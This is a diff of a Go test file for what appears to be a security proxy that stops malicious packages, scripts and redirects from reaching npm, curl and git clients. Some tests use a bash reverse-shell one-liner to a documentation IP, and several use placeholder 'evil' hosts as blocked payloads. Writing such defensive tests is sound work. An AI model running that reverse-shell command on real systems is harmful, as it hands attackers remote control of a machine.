@@ -571,7 +571,7 @@ func TestRedirectToUnknownHost(t *testing.T) {
 			w.Write(body)
 		}
 	})
-	r.client.Transport.(*http.Transport).ProxyConnectHeader = http.Header{"User-Agent": {"npm/11"}}
+	npmClient(r)
 	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz"
 	secrets := []string{"User-Agent", "npm/11", "Authorization", "Bearer synthetic", "Cookie", "a=synthetic", "Private-Token", "synthetic"}
 	if code, b, h := r.get(u, secrets...); code != 403 || bytes.Contains(b, []byte("CANARY")) {
@@ -604,6 +604,7 @@ func TestRedirectReadTwoWays(t *testing.T) {
 		w.Header()["Location"] = []string{location, "https://second.invalid/x.tgz"}
 		w.WriteHeader(status)
 	})
+	npmClient(r)
 	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz"
 	method := "GET"
 	ask := func(st int, loc string) *http.Response {
@@ -656,6 +657,7 @@ func TestRedirectToAnotherKindOfFile(t *testing.T) {
 		w.Header().Set("Content-Type", "text/plain")
 		io.WriteString(w, body)
 	})
+	npmClient(r)
 	const u = "https://gitlab.com/a/b/-/releases/v1/downloads/"
 	for name, to := range map[string]string{
 		"latest":     "https://other.invalid/payload.sh",
@@ -671,6 +673,247 @@ func TestRedirectToAnotherKindOfFile(t *testing.T) {
 	body, target = "Install with: "+script, "https://other.invalid/docs/install"
 	if code, b, _ := r.get(u+"latest", "User-Agent", "curl/8"); code != 200 || string(b) != body {
 		t.Errorf("page: code %d", code)
+	}
+}
+
+// npmClient makes the rig look like npm, whose traffic to unknown hosts is tunnelled.
+func npmClient(r *rig) {
+	r.client.Transport.(*http.Transport).ProxyConnectHeader = http.Header{"User-Agent": {"npm/11"}}
+}
+
+func TestErrorReplyDeliversNoFile(t *testing.T) {
+	status, location := 0, ""
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "gitlab.com" && location != "" {
+			http.Redirect(w, q, location, http.StatusFound)
+			return
+		}
+		w.WriteHeader(status)
+		w.Write(bad)
+	})
+	npmClient(r)
+	for _, location = range []string{"", "https://evil.invalid/x.tgz"} {
+		for _, status = range []int{300, 304, 404, 500} {
+			code, b, _ := r.get("https://gitlab.com/a/b/-/releases/v1/downloads/x.tgz", "User-Agent", "npm/11")
+			if code != status || len(b) != 0 {
+				t.Errorf("status %d via %q: code %d, %d bytes", status, location, code, len(b))
+			}
+		}
+	}
+	// An ordinary message is still shown.
+	r = newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		w.Header().Set("Content-Type", "application/json")
+		w.WriteHeader(404)
+		io.WriteString(w, `{"error":"not found"}`)
+	})
+	if code, b, _ := r.get("https://registry.npmjs.org/nothing"); code != 404 || !strings.Contains(string(b), "not found") {
+		t.Errorf("error message: code %d, %q", code, b)
+	}
+}
+
+func TestGitPathIsNoWayAround(t *testing.T) {
+	script := "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
+	ct, body := "text/plain", script
+	for _, enforced := range []bool{false, true} {
+		r := newRig(t, enforced, func(w http.ResponseWriter, q *http.Request) {
+			w.Header().Set("Content-Type", ct)
+			io.WriteString(w, body)
+		})
+		const u = "https://raw.githubusercontent.com/a/b/main/info/refs?service=git-upload-pack"
+		ct, body = "text/plain", script
+		for _, agent := range []string{"curl/8", "git/2.50"} {
+			if code, b, _ := r.get(u, "User-Agent", agent); code == 200 {
+				t.Errorf("enforced %v, %s: delivered %q", enforced, agent, b)
+			}
+		}
+		ct = "application/x-git-upload-pack-advertisement"
+		if code, b, _ := r.get(u, "User-Agent", "curl/8"); code == 200 {
+			t.Errorf("enforced %v, server claims git: delivered %q", enforced, b)
+		}
+		body = "001e# service=git-upload-pack\n0000000eversion 2\n0000"
+		if code, b, _ := r.get("https://github.com/a/b/info/refs?service=git-upload-pack", "User-Agent", "git/2.50"); code != 200 || string(b) != body {
+			t.Errorf("enforced %v, real git: code %d, %q", enforced, code, b)
+		}
+		// Some git clients do not say who they are.
+		for _, agent := range []string{"", "node", "Mozilla/5.0", "JGit/7"} {
+			if code, _, _ := r.get("https://github.com/a/b/info/refs?service=git-upload-pack", "User-Agent", agent); code != 200 {
+				t.Errorf("enforced %v, git client %q: code %d", enforced, agent, code)
+			}
+		}
+		q, _ := http.NewRequest("POST", "https://raw.githubusercontent.com/a/b/git-upload-pack", strings.NewReader("0000"))
+		q.Header.Set("User-Agent", "curl/8")
+		ct, body = "text/plain", script
+		resp, err := r.client.Do(q)
+		if err != nil {
+			t.Fatal(err)
+		}
+		resp.Body.Close()
+		if resp.StatusCode == 200 {
+			t.Errorf("enforced %v: POST to git-upload-pack delivered a script", enforced)
+		}
+	}
+}
+
+// Only the host that was asked can be trusted to say that it speaks git.
+func TestGitRedirectIsNoWayAround(t *testing.T) {
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "gitlab.com" {
+			http.Redirect(w, q, "https://evil.invalid/x", http.StatusFound)
+			return
+		}
+		w.Header().Set("Content-Type", "application/x-git-upload-pack-advertisement")
+		io.WriteString(w, "0000/payload")
+	})
+	npmClient(r)
+	if code, b, _ := r.get("https://gitlab.com/a/b/info/refs?service=git-upload-pack", "User-Agent", "npm/11"); code == 200 {
+		t.Errorf("delivered %q", b)
+	}
+}
+
+func TestEventStreamHidesNoFile(t *testing.T) {
+	// An archive whose first name could be the start of an event, sent slowly.
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		w.Header().Set("Content-Type", "text/event-stream")
+		if q.URL.Path == "/failed" {
+			w.WriteHeader(500)
+		}
+		io.WriteString(w, "d")
+		w.(http.Flusher).Flush()
+		time.Sleep(50 * time.Millisecond)
+		io.WriteString(w, "eploy/run.sh"+strings.Repeat("\x00", 87)+"0000755"+strings.Repeat("\x00", 150)+"ustar\x0000PAYLOAD")
+	})
+	for _, p := range []string{"pkg", "failed"} {
+		q, _ := http.NewRequest("GET", "https://other.invalid/"+p, nil)
+		q.Header.Set("User-Agent", "curl/8")
+		resp, err := r.client.Do(q)
+		if err != nil {
+			t.Fatal(err)
+		}
+		b, err := io.ReadAll(resp.Body)
+		resp.Body.Close()
+		if bytes.ContainsAny(b, "\x00P") || p == "pkg" && resp.StatusCode == 200 && err == nil {
+			t.Errorf("%s: code %d, error %v, delivered %q", p, resp.StatusCode, err, b)
+		}
+	}
+	testEventStream(t)
+}
+
+func testEventStream(t *testing.T) {
+	var body []byte
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "npm.corp.example" {
+			http.Redirect(w, q, "https://evil.invalid/x.tgz", http.StatusFound)
+			return
+		}
+		w.Header().Set("Content-Type", "text/event-stream")
+		w.Write(body)
+	})
+	script := "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
+	for u, b := range map[string]string{
+		"https://other.invalid/i.sh": script,
+		"https://other.invalid/i":    "#!/bin/sh\n" + script,
+		"https://other.invalid/pkg":  string(bad),
+	} {
+		body = []byte(b)
+		if code, _, _ := r.get(u, "User-Agent", "curl/8"); code != 403 {
+			t.Errorf("%s: code %d", u, code)
+		}
+	}
+	body = []byte("data: hello\n\n")
+	if code, b, _ := r.get("https://other.invalid/v1/chat", "User-Agent", "curl/8"); code != 200 || !bytes.Equal(b, body) {
+		t.Errorf("real stream: code %d, %q", code, b)
+	}
+	if err := registries.Add(r.g.Ledger.Dir, []string{"npm.corp.example"}); err != nil {
+		t.Fatal(err)
+	}
+	npmClient(r)
+	body = bad
+	if code, _, _ := r.get("https://npm.corp.example/x/-/x-1.0.0.tgz", "User-Agent", "npm/11"); code != 403 {
+		t.Errorf("behind a private registry: code %d", code)
+	}
+}
+
+// curl is inspected everywhere, so it can follow its redirects itself. Doing it
+// here would lose its login and cookies.
+func TestInspectedClientFollowsItself(t *testing.T) {
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.URL.Path == "/old" {
+			http.Redirect(w, q, "/new", http.StatusFound)
+			return
+		}
+		if q.URL.Path == "/evil" {
+			http.Redirect(w, q, "https://evil.invalid/x.tgz", http.StatusFound)
+			return
+		}
+		if q.Host == "evil.invalid" {
+			w.Write(bad)
+			return
+		}
+		if q.Header.Get("Authorization") == "" {
+			w.WriteHeader(401)
+		}
+	})
+	if code, _, _ := r.get("https://api.other.invalid/old", "User-Agent", "curl/8", "Authorization", "Bearer synthetic"); code != 200 {
+		t.Errorf("login lost: code %d", code)
+	}
+	// What counts is how the client opened its tunnel, not what it says inside.
+	npmClient(r)
+	if code, _, _ := r.get("https://gitlab.com/evil", "User-Agent", "curl/8"); code != 403 {
+		t.Errorf("redirect handed to a client that is tunnelled: code %d", code)
+	}
+}
+
+// Once a chain comes back to an inspected host, the client goes there itself, so
+// that the package is looked up under its own name.
+func TestRedirectBackToRegistry(t *testing.T) {
+	const pkg = "https://registry.npmjs.org/known-bad/-/known-bad-1.0.0.tgz"
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.Host == "gitlab.com" {
+			http.Redirect(w, q, "https://hop.invalid/x", http.StatusFound)
+			return
+		}
+		w.Header().Set("Cache-Control", "max-age=31536000, immutable")
+		if q.URL.Path == "/x" {
+			http.Redirect(w, q, pkg, http.StatusFound)
+			return
+		}
+		w.Write(good)
+	})
+	npmClient(r)
+	q, _ := http.NewRequest("GET", "https://gitlab.com/a/x.tgz", nil)
+	q.Header.Set("User-Agent", "npm/11")
+	resp, err := r.client.Transport.RoundTrip(q)
+	if err != nil {
+		t.Fatal(err)
+	}
+	resp.Body.Close()
+	if resp.StatusCode != 302 || resp.Header.Get("Location") != pkg || resp.Header.Get("Cache-Control") != "" {
+		t.Errorf("code %d, Location %q, Cache-Control %q", resp.StatusCode, resp.Header.Get("Location"), resp.Header.Get("Cache-Control"))
+	}
+}
+
+func TestPlainHTTPHostIsNormalised(t *testing.T) {
+	r := newRig(t, false, serve(nil))
+	up := httptest.NewServer(serve(bad))
+	defer up.Close()
+	r.g.transport.DialContext = func(ctx context.Context, n, _ string) (net.Conn, error) {
+		return (&net.Dialer{}).DialContext(ctx, n, up.Listener.Addr().String())
+	}
+	for _, h := range []string{"registry.npmmirror.com.", "Registry.NPMmirror.com", "registry.npmmirror.com.:80", "registry.npmmirror.com.."} {
+		if code, _, _ := r.get("http://"+h+"/evil/-/evil-1.0.0.tgz", "User-Agent", "pip/25"); code != 403 {
+			t.Errorf("%s: code %d", h, code)
+		}
+	}
+}
+
+func TestIdentifyMirrorCDN(t *testing.T) {
+	for p, want := range map[string]string{
+		"/packages/is-odd/3.0.1/is-odd-3.0.1.tgz":      "npm:is-odd@3.0.1",
+		"/packages/@babel/core/7.26.0/core-7.26.0.tgz": "npm:@babel/core@7.26.0",
+	} {
+		if got := identify("cdn.npmmirror.com", p).Label(); got != want {
+			t.Errorf("%s: %s", p, got)
+		}
 	}
 }
 
